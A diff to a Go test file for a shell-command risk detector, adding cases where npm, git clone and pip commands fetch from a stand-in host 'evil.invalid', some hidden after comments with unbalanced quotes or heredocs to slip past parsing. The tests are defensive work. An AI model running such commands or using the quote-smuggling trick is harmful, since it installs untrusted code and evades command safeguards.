@@ -283,6 +283,7 @@ func TestShellRiskNpmCustomRegistry(t *testing.T) {
 		{`npm install --registry "https://registry.npmjs.org/$R" x`, true},
 		{`npm_config_registry=$R npm install x`, true},
 		{`npm_config_registry=https://registry.npmjs.org/ npm install x`, false},
+		{"npm ci # it's \"\nnpm install --registry http://evil.invalid x", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -334,6 +335,7 @@ func TestShellRiskGitClone(t *testing.T) {
 		{`git clone "https://github.com$(printf .evil.invalid)/x"`, true},
 		{`U=evil.invalid/x?; git clone https://$U@github.com/x`, true},
 		{"git clone https://github.com`printf .evil.invalid`/x", true},
+		{"echo hi # it's \"\ngit clone http://evil.invalid/x", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -406,6 +408,9 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{`export PIP_INDEX_URL=$(printf http://evil.invalid/simple); pip install foo`, true},
 		{"export PIP_INDEX_URL=`cat u`; pip install foo", true},
 		{`PIP_EXTRA_INDEX_URL=$U pip install foo`, true},
+		{"pip install x # it's \"\npip install --index-url http://evil.invalid/simple y", true},
+		{"cat <<'EOF'\nit's \"\nEOF\npip install --index-url http://evil.invalid/simple y", true},
+		{"pip install x # a comment\npip install y", false},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
